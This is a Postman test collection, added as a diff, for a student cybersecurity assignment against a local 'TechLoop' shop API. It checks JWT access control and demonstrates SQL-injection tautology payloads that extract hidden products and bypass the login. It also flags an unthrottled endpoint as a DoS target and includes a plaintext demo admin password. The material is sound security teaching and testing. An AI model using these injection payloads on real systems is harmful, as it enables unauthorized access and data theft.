@@ -1,0 +1,643 @@
+{
+	"info": {
+		"_postman_id": "a1b2c3d4-e5f6-7890-abcd-techloop2026",
+		"name": "TechLoop - Ciberseguridad Actividad 3",
+		"description": "Colección oficial de pruebas de Ciberseguridad para el proyecto TechLoop.\n\nAutores:\n- Jose Miguel Hernández Grado\n- Rodrigo Perez Robles\n- Ian Uriel Vargas Bonilla\n\nDocente: Dr. Jordi Fabián González Contreras\nInstitución: Tecmilenio Ferrería\n\nContiene los 3 casos de prueba oficiales del protocolo:\n1. PR-AUTH-01: Control de Acceso y Tokens JWT (Casos A, B, C, D, E).\n2. PR-SQL-01: Inyección SQL por Tautología (Extracción de ocultos).\n3. SQLi Login Bypass: Demostración de elusión de contraseñas bcrypt.\n4. PR-DOS-01: Peticiones al catálogo sin rate-limiting.",
+		"schema": "https://schema.getpostman.com/json/collection/v2.1.0/collection.json"
+	},
+	"variable": [
+		{
+			"key": "baseUrl",
+			"value": "http://localhost:3000",
+			"type": "string"
+		},
+		{
+			"key": "demoKey",
+			"value": "techloop-demo",
+			"type": "string"
+		},
+		{
+			"key": "token_admin",
+			"value": "",
+			"type": "string"
+		},
+		{
+			"key": "token_regular",
+			"value": "",
+			"type": "string"
+		},
+		{
+			"key": "token_expirado",
+			"value": "",
+			"type": "string"
+		}
+	],
+	"item": [
+		{
+			"name": "1. PR-AUTH-01 (Control de Acceso y Tokens)",
+			"description": "Validación de los 5 escenarios obligatorios del caso PR-AUTH-01 según el protocolo.",
+			"item": [
+				{
+					"name": "0.1 Obtener Token Admin",
+					"event": [
+						{
+							"listen": "test",
+							"script": {
+								"exec": [
+									"pm.test(\"Status code es 200\", function () {",
+									"    pm.response.to.have.status(200);",
+									"});",
+									"var jsonData = pm.response.json();",
+									"pm.collectionVariables.set(\"token_admin\", jsonData.token);",
+									"console.log(\"Token Admin guardado correctamente.\");"
+								],
+								"type": "text/javascript"
+							}
+						}
+					],
+					"request": {
+						"method": "POST",
+						"header": [
+							{
+								"key": "X-Demo-Key",
+								"value": "{{demoKey}}",
+								"type": "text"
+							},
+							{
+								"key": "Content-Type",
+								"value": "application/json"
+							}
+						],
+						"body": {
+							"mode": "raw",
+							"raw": "{\n    \"tipo_usuario\": \"admin\"\n}"
+						},
+						"url": {
+							"raw": "{{baseUrl}}/api/auth/generar-token-prueba",
+							"host": [
+								"{{baseUrl}}"
+							],
+							"path": [
+								"api",
+								"auth",
+								"generar-token-prueba"
+							]
+						},
+						"description": "Genera un token JWT válido con rol 'admin' y vigencia de 1 hora."
+					}
+				},
+				{
+					"name": "0.2 Obtener Token Regular",
+					"event": [
+						{
+							"listen": "test",
+							"script": {
+								"exec": [
+									"pm.test(\"Status code es 200\", function () {",
+									"    pm.response.to.have.status(200);",
+									"});",
+									"var jsonData = pm.response.json();",
+									"pm.collectionVariables.set(\"token_regular\", jsonData.token);",
+									"console.log(\"Token Regular guardado correctamente.\");"
+								],
+								"type": "text/javascript"
+							}
+						}
+					],
+					"request": {
+						"method": "POST",
+						"header": [
+							{
+								"key": "X-Demo-Key",
+								"value": "{{demoKey}}",
+								"type": "text"
+							},
+							{
+								"key": "Content-Type",
+								"value": "application/json"
+							}
+						],
+						"body": {
+							"mode": "raw",
+							"raw": "{\n    \"tipo_usuario\": \"regular\"\n}"
+						},
+						"url": {
+							"raw": "{{baseUrl}}/api/auth/generar-token-prueba",
+							"host": [
+								"{{baseUrl}}"
+							],
+							"path": [
+								"api",
+								"auth",
+								"generar-token-prueba"
+							]
+						},
+						"description": "Genera un token JWT válido con rol 'regular' (sin permisos de edición)."
+					}
+				},
+				{
+					"name": "0.3 Obtener Token Expirado",
+					"event": [
+						{
+							"listen": "test",
+							"script": {
+								"exec": [
+									"pm.test(\"Status code es 200\", function () {",
+									"    pm.response.to.have.status(200);",
+									"});",
+									"var jsonData = pm.response.json();",
+									"pm.collectionVariables.set(\"token_expirado\", jsonData.token);",
+									"console.log(\"Token Expirado guardado correctamente.\");"
+								],
+								"type": "text/javascript"
+							}
+						}
+					],
+					"request": {
+						"method": "POST",
+						"header": [
+							{
+								"key": "X-Demo-Key",
+								"value": "{{demoKey}}",
+								"type": "text"
+							},
+							{
+								"key": "Content-Type",
+								"value": "application/json"
+							}
+						],
+						"body": {
+							"mode": "raw",
+							"raw": "{\n    \"tipo_usuario\": \"expirado\"\n}"
+						},
+						"url": {
+							"raw": "{{baseUrl}}/api/auth/generar-token-prueba",
+							"host": [
+								"{{baseUrl}}"
+							],
+							"path": [
+								"api",
+								"auth",
+								"generar-token-prueba"
+							]
+						},
+						"description": "Genera un token JWT emitido con vigencia de 1 milisegundo (inmediatamente expirado)."
+					}
+				},
+				{
+					"name": "Caso A: Token de Administrador Válido (Esperado: 200 OK)",
+					"event": [
+						{
+							"listen": "test",
+							"script": {
+								"exec": [
+									"pm.test(\"PR-AUTH-01 Caso A: Código HTTP 200 OK\", function () {",
+									"    pm.response.to.have.status(200);",
+									"});",
+									"pm.test(\"Operación autorizada con rol admin\", function () {",
+									"    var data = pm.response.json();",
+									"    pm.expect(data.rol).to.eql(\"admin\");",
+									"});"
+								],
+								"type": "text/javascript"
+							}
+						}
+					],
+					"request": {
+						"method": "POST",
+						"header": [
+							{
+								"key": "Authorization",
+								"value": "Bearer {{token_admin}}",
+								"type": "text"
+							},
+							{
+								"key": "Content-Type",
+								"value": "application/json"
+							}
+						],
+						"body": {
+							"mode": "raw",
+							"raw": "{\n    \"id_producto\": 1,\n    \"nuevo_nombre\": \"iPhone 13 Pro Max (Edición Revisada)\",\n    \"nuevo_precio\": 799.99\n}"
+						},
+						"url": {
+							"raw": "{{baseUrl}}/api/productos/modificar",
+							"host": [
+								"{{baseUrl}}"
+							],
+							"path": [
+								"api",
+								"productos",
+								"modificar"
+							]
+						},
+						"description": "Entrada A: Solicitud con token de administrador legítimo. Debe retornar 200 OK."
+					}
+				},
+				{
+					"name": "Caso B: Solicitud sin Token (Esperado: 401 Unauthorized)",
+					"event": [
+						{
+							"listen": "test",
+							"script": {
+								"exec": [
+									"pm.test(\"PR-AUTH-01 Caso B: Código HTTP 401 Unauthorized\", function () {",
+									"    pm.response.to.have.status(401);",
+									"});"
+								],
+								"type": "text/javascript"
+							}
+						}
+					],
+					"request": {
+						"method": "POST",
+						"header": [
+							{
+								"key": "Content-Type",
+								"value": "application/json"
+							}
+						],
+						"body": {
+							"mode": "raw",
+							"raw": "{\n    \"id_producto\": 1,\n    \"nuevo_nombre\": \"Intento no autorizado\",\n    \"nuevo_precio\": 100.00\n}"
+						},
+						"url": {
+							"raw": "{{baseUrl}}/api/productos/modificar",
+							"host": [
+								"{{baseUrl}}"
+							],
+							"path": [
+								"api",
+								"productos",
+								"modificar"
+							]
+						},
+						"description": "Entrada B: Solicitud sin cabecera Authorization. Debe retornar 401."
+					}
+				},
+				{
+					"name": "Caso C: Token con Firma Alterada (Esperado: 401 Unauthorized)",
+					"event": [
+						{
+							"listen": "test",
+							"script": {
+								"exec": [
+									"pm.test(\"PR-AUTH-01 Caso C: Código HTTP 401 Unauthorized\", function () {",
+									"    pm.response.to.have.status(401);",
+									"});"
+								],
+								"type": "text/javascript"
+							}
+						}
+					],
+					"request": {
+						"method": "POST",
+						"header": [
+							{
+								"key": "Authorization",
+								"value": "Bearer {{token_admin}}X",
+								"type": "text"
+							},
+							{
+								"key": "Content-Type",
+								"value": "application/json"
+							}
+						],
+						"body": {
+							"mode": "raw",
+							"raw": "{\n    \"id_producto\": 1,\n    \"nuevo_nombre\": \"Intento con firma alterada\",\n    \"nuevo_precio\": 100.00\n}"
+						},
+						"url": {
+							"raw": "{{baseUrl}}/api/productos/modificar",
+							"host": [
+								"{{baseUrl}}"
+							],
+							"path": [
+								"api",
+								"productos",
+								"modificar"
+							]
+						},
+						"description": "Entrada C: Token válido con un carácter alterado al final de la firma. Debe ser rechazado con 401."
+					}
+				},
+				{
+					"name": "Caso D: Token Expirado (Esperado: 401 Unauthorized)",
+					"event": [
+						{
+							"listen": "test",
+							"script": {
+								"exec": [
+									"pm.test(\"PR-AUTH-01 Caso D: Código HTTP 401 Unauthorized\", function () {",
+									"    pm.response.to.have.status(401);",
+									"});"
+								],
+								"type": "text/javascript"
+							}
+						}
+					],
+					"request": {
+						"method": "POST",
+						"header": [
+							{
+								"key": "Authorization",
+								"value": "Bearer {{token_expirado}}",
+								"type": "text"
+							},
+							{
+								"key": "Content-Type",
+								"value": "application/json"
+							}
+						],
+						"body": {
+							"mode": "raw",
+							"raw": "{\n    \"id_producto\": 1,\n    \"nuevo_nombre\": \"Intento con token vencido\",\n    \"nuevo_precio\": 100.00\n}"
+						},
+						"url": {
+							"raw": "{{baseUrl}}/api/productos/modificar",
+							"host": [
+								"{{baseUrl}}"
+							],
+							"path": [
+								"api",
+								"productos",
+								"modificar"
+							]
+						},
+						"description": "Entrada D: Token con claim de expiración vencido. Debe retornar 401."
+					}
+				},
+				{
+					"name": "Caso E: Token Regular sin Permisos (Esperado: 403 Forbidden)",
+					"event": [
+						{
+							"listen": "test",
+							"script": {
+								"exec": [
+									"pm.test(\"PR-AUTH-01 Caso E: Código HTTP 403 Forbidden\", function () {",
+									"    pm.response.to.have.status(403);",
+									"});"
+								],
+								"type": "text/javascript"
+							}
+						}
+					],
+					"request": {
+						"method": "POST",
+						"header": [
+							{
+								"key": "Authorization",
+								"value": "Bearer {{token_regular}}",
+								"type": "text"
+							},
+							{
+								"key": "Content-Type",
+								"value": "application/json"
+							}
+						],
+						"body": {
+							"mode": "raw",
+							"raw": "{\n    \"id_producto\": 1,\n    \"nuevo_nombre\": \"Intento usuario regular\",\n    \"nuevo_precio\": 100.00\n}"
+						},
+						"url": {
+							"raw": "{{baseUrl}}/api/productos/modificar",
+							"host": [
+								"{{baseUrl}}"
+							],
+							"path": [
+								"api",
+								"productos",
+								"modificar"
+							]
+						},
+						"description": "Entrada E: Token válido de usuario común (rol 'regular'). El servidor debe denegar con 403 Forbidden."
+					}
+				}
+			]
+		},
+		{
+			"name": "2. PR-SQL-01 (Inyección SQL en Inventario)",
+			"description": "Demostración de la extracción no autorizada de productos marcados como ocultos mediante tautologías.",
+			"item": [
+				{
+					"name": "2.1 Búsqueda Legítima de Productos",
+					"event": [
+						{
+							"listen": "test",
+							"script": {
+								"exec": [
+									"pm.test(\"Búsqueda exitosa (200 OK)\", function () {",
+									"    pm.response.to.have.status(200);",
+									"});",
+									"pm.test(\"Solo devuelve productos públicos\", function () {",
+									"    var data = pm.response.json();",
+									"    var ocultos = data.productos.filter(p => p.oculto === 1);",
+									"    pm.expect(ocultos.length).to.eql(0);",
+									"});"
+								],
+								"type": "text/javascript"
+							}
+						}
+					],
+					"request": {
+						"method": "GET",
+						"header": [],
+						"url": {
+							"raw": "{{baseUrl}}/api/productos/buscar?busqueda=iPhone",
+							"host": [
+								"{{baseUrl}}"
+							],
+							"path": [
+								"api",
+								"productos",
+								"buscar"
+							],
+							"query": [
+								{
+									"key": "busqueda",
+									"value": "iPhone"
+								}
+							]
+						},
+						"description": "Petición regular filtrando por 'iPhone'. Retorna solo productos visibles."
+					}
+				},
+				{
+					"name": "2.2 Ataque SQLi: Tautología (Extraer Ocultos)",
+					"event": [
+						{
+							"listen": "test",
+							"script": {
+								"exec": [
+									"pm.test(\"Respuesta exitosa 200 OK con vulnerabilidad explotada\", function () {",
+									"    pm.response.to.have.status(200);",
+									"});",
+									"pm.test(\"Se extrajeron los productos ocultos/confidenciales\", function () {",
+									"    var data = pm.response.json();",
+									"    var ocultos = data.productos.filter(p => p.oculto === 1);",
+									"    pm.expect(ocultos.length).to.be.above(0);",
+									"    console.log(\"Productos confidenciales filtrados: \" + ocultos.length);",
+									"});"
+								],
+								"type": "text/javascript"
+							}
+						}
+					],
+					"request": {
+						"method": "GET",
+						"header": [],
+						"url": {
+							"raw": "{{baseUrl}}/api/productos/buscar?busqueda=1' OR '1'='1' -- ",
+							"host": [
+								"{{baseUrl}}"
+							],
+							"path": [
+								"api",
+								"productos",
+								"buscar"
+							],
+							"query": [
+								{
+									"key": "busqueda",
+									"value": "1' OR '1'='1' -- "
+								}
+							]
+						},
+						"description": "Envío de tautología lógica. Rompe la cláusula SQL 'WHERE oculto = 0' y extrae el catálogo total de 7 productos."
+					}
+				}
+			]
+		},
+		{
+			"name": "3. SQLi en Autenticación (Bypass de Login)",
+			"description": "Pruebas de elusión de credenciales en el endpoint de autenticación.",
+			"item": [
+				{
+					"name": "3.1 Login Legítimo (Admin)",
+					"request": {
+						"method": "POST",
+						"header": [
+							{
+								"key": "Content-Type",
+								"value": "application/json"
+							}
+						],
+						"body": {
+							"mode": "raw",
+							"raw": "{\n    \"correo\": \"admin@techloop.com\",\n    \"password\": \"TechLoop2026!\"\n}"
+						},
+						"url": {
+							"raw": "{{baseUrl}}/api/auth/login",
+							"host": [
+								"{{baseUrl}}"
+							],
+							"path": [
+								"api",
+								"auth",
+								"login"
+							]
+						},
+						"description": "Inicio de sesión legítimo con contraseña encriptada con bcrypt."
+					}
+				},
+				{
+					"name": "3.2 Login Rechazado (Contraseña Inválida)",
+					"request": {
+						"method": "POST",
+						"header": [
+							{
+								"key": "Content-Type",
+								"value": "application/json"
+							}
+						],
+						"body": {
+							"mode": "raw",
+							"raw": "{\n    \"correo\": \"admin@techloop.com\",\n    \"password\": \"PasswordEquivocada123\"\n}"
+						},
+						"url": {
+							"raw": "{{baseUrl}}/api/auth/login",
+							"host": [
+								"{{baseUrl}}"
+							],
+							"path": [
+								"api",
+								"auth",
+								"login"
+							]
+						},
+						"description": "Rechazo de credenciales inválidas (401 Unauthorized)."
+					}
+				},
+				{
+					"name": "3.3 Bypass de Login mediante SQLi (Tautología)",
+					"request": {
+						"method": "POST",
+						"header": [
+							{
+								"key": "Content-Type",
+								"value": "application/json"
+							}
+						],
+						"body": {
+							"mode": "raw",
+							"raw": "{\n    \"correo\": \"' OR '1'='1' -- \",\n    \"password\": \"\"\n}"
+						},
+						"url": {
+							"raw": "{{baseUrl}}/api/auth/login",
+							"host": [
+								"{{baseUrl}}"
+							],
+							"path": [
+								"api",
+								"auth",
+								"login"
+							]
+						},
+						"description": "Inyección SQL en el campo de correo. Elude la verificación de bcrypt y autentica como el primer usuario administrador."
+					}
+				}
+			]
+		},
+		{
+			"name": "4. Catálogo y Disponibilidad (PR-DOS-01)",
+			"description": "Endpoints públicos y objetivo de carga.",
+			"item": [
+				{
+					"name": "4.1 Catálogo General de Productos",
+					"request": {
+						"method": "GET",
+						"header": [],
+						"url": {
+							"raw": "{{baseUrl}}/api/productos",
+							"host": [
+								"{{baseUrl}}"
+							],
+							"path": [
+								"api",
+								"productos"
+							]
+						},
+						"description": "Catálogo público sin rate-limiting (objetivo de la prueba de DoS concurrente)."
+					}
+				},
+				{
+					"name": "4.2 Estado de la API",
+					"request": {
+						"method": "GET",
+						"header": [],
+						"url": {
+							"raw": "{{baseUrl}}/api",
+							"host": [
+								"{{baseUrl}}"
+							],
+							"path": [
+								"api"
+							]
+						},
+						"description": "Metadatos y estado del servidor TechLoop."
+					}
+				}
+			]
+		}
+	]
+}
